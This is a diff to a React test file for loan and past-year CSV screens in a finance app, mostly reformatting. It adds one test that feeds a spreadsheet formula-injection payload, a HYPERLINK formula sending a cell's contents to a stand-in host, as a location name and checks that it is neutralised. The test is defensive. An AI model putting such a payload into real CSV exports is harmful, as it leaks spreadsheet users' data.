@@ -1,16 +1,6 @@
 import { fireEvent, render, screen, waitFor } from "@testing-library/react";
 import { NodeKindKey, type LoanView, type NodeView } from "../bindings/organization/organization";
-import {
-  LoansScreen,
-  PastYearsScreen,
-  balanceText,
-  currentTerms,
-  parsePastYears,
-  previewTotals,
-  splitCsv,
-  templateCsv,
-  type LoanActions,
-} from "./OwnerMoneySections";
+import { LoansScreen, PastYearsScreen, balanceText, currentTerms, parsePastYears, previewTotals, splitCsv, templateCsv, type LoanActions } from "./OwnerMoneySections";
 
 const loc = (id: bigint, name: string, kind = NodeKindKey.Location): NodeView => ({ id, name, kind, time_zone: "America/Chicago", archived: false });
 const PLACES = [loc(10n, "Seattle"), loc(11n, "Portland, OR")];
@@ -52,9 +42,7 @@ test("loans show today's terms, and a new loan needs a rate", async () => {
   fireEvent.click(screen.getByLabelText("Interest only"));
   fireEvent.click(screen.getByRole("button", { name: "Save" }));
   await waitFor(() =>
-    expect(a.save).toHaveBeenCalledWith(
-      expect.objectContaining({ name: "Line of credit", balance_cents: 4_000_000n, terms: [expect.objectContaining({ rate_bp: 900, payment_cents: undefined })] }),
-    ),
+    expect(a.save).toHaveBeenCalledWith(expect.objectContaining({ name: "Line of credit", balance_cents: 4_000_000n, terms: [expect.objectContaining({ rate_bp: 900, payment_cents: undefined })] })),
   );
   fireEvent.click(screen.getByRole("button", { name: "Archive SBA 7(a) loan" }));
   await waitFor(() => expect(a.archive).toHaveBeenCalledWith(1n, true));
@@ -64,11 +52,21 @@ test("the template lists each location, and CSV quotes survive", () => {
   const t = templateCsv(PLACES, new Date(2026, 11, 12));
   expect(t.split("\n")[0]).toBe("month,location,revenue,labor,rent,other_costs,customers,staff");
   expect(t).toContain('2026-11,"Portland, OR",0,0,0,0,,');
-  expect(splitCsv('a,"b, c","d ""q"""\r\n1,2,3\n')).toEqual([["a", "b, c", 'd "q"'], ["1", "2", "3"]]);
+  expect(splitCsv('a,"b, c","d ""q"""\r\n1,2,3\n')).toEqual([
+    ["a", "b, c", 'd "q"'],
+    ["1", "2", "3"],
+  ]);
+});
+
+test("a place named like a formula is neutralised in the template and read back as named (#202)", () => {
+  const evil = [loc(12n, '=HYPERLINK("https://x/?"&A2,"x")')];
+  const t = templateCsv(evil, new Date(2026, 11, 12));
+  expect(t).toContain(`"'=HYPERLINK(`);
+  expect(splitCsv(t)[1][1]).toBe('=HYPERLINK("https://x/?"&A2,"x")');
 });
 
 test("reads a filled template into rows and per-year totals", () => {
-  const csv = "month,location,revenue,labor,rent,other_costs,customers,staff\n2025-12,Seattle,\"$100,000\",40000,10000,20000,400,\n2026-01,portland, or,50000,20000,5000,0,,6\n";
+  const csv = 'month,location,revenue,labor,rent,other_costs,customers,staff\n2025-12,Seattle,"$100,000",40000,10000,20000,400,\n2026-01,portland, or,50000,20000,5000,0,,6\n';
   const fixed = csv.replace("portland, or", '"portland, or"');
   const { rows, errors } = parsePastYears(fixed, PLACES);
   expect(errors).toEqual([]);
